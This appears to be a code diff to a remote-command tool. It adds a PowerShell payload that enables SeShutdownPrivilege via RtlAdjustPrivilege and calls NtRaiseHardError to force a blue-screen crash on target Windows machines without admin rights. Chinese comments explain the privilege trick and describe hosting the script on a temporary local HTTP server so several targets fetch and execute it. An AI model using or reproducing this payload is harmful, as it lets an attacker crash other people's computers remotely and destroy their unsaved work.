@@ -33,3 +33,34 @@ COMMAND_MAX_BYTES = (len(basicCMD['-c']) - COMMAND_OFFSET - 2) // 2 * 2
 
 
 LOGOFF_COMMAND = "shutdown /l"
+
+
+# 蓝屏：先启用关机特权，再让内核按硬错误蓝屏。命令通道只有普通用户令牌，
+# 但 SeShutdownPrivilege（关闭系统）在工作站默认授予 Users，只是默认禁用，
+# RtlAdjustPrivilege 可自行启用，因此不需要管理员，也不依赖计划任务。
+# 特权号 19 是 SeShutdownPrivilege；状态码 0xC0000420 传给有符号参数时写成
+# 负数；响应选项 6 表示关机，系统立刻按这个状态码蓝屏并重启。
+BLUE_SCREEN_PRIVILEGE = 19
+
+BLUE_SCREEN_STATUS = -1073740768
+
+BLUE_SCREEN_RESPONSE = 6
+
+BLUE_SCREEN_SCRIPT = (
+    "$r=0;Add-Type -Name W -Namespace N -MemberDefinition "
+    "'[DllImport(\"ntdll.dll\")]public static extern int "
+    "RtlAdjustPrivilege(int a,int b,int c,out int r);"
+    "[DllImport(\"ntdll.dll\")]public static extern int "
+    "NtRaiseHardError(int a,int b,int c,int d,int e,out int f);';"
+    "[void][N.W]::RtlAdjustPrivilege(%d,1,0,[ref]$r);"
+    "[void][N.W]::NtRaiseHardError(%d,0,0,0,%d,[ref]$r)"
+    % (BLUE_SCREEN_PRIVILEGE, BLUE_SCREEN_STATUS, BLUE_SCREEN_RESPONSE)
+)
+
+# 蓝屏脚本有三百多个字符，超过命令通道单条上限，改由本机临时 HTTP 服务托管：
+# 目标发一条命令取回后直接执行，多台目标共用同一个端口，服务到点自关。
+BLUE_SCREEN_PATH = "/bs.ps1"
+
+BLUE_SCREEN_SERVE_SECONDS = 60
+
+BLUE_SCREEN_WAIT_SECONDS = 15
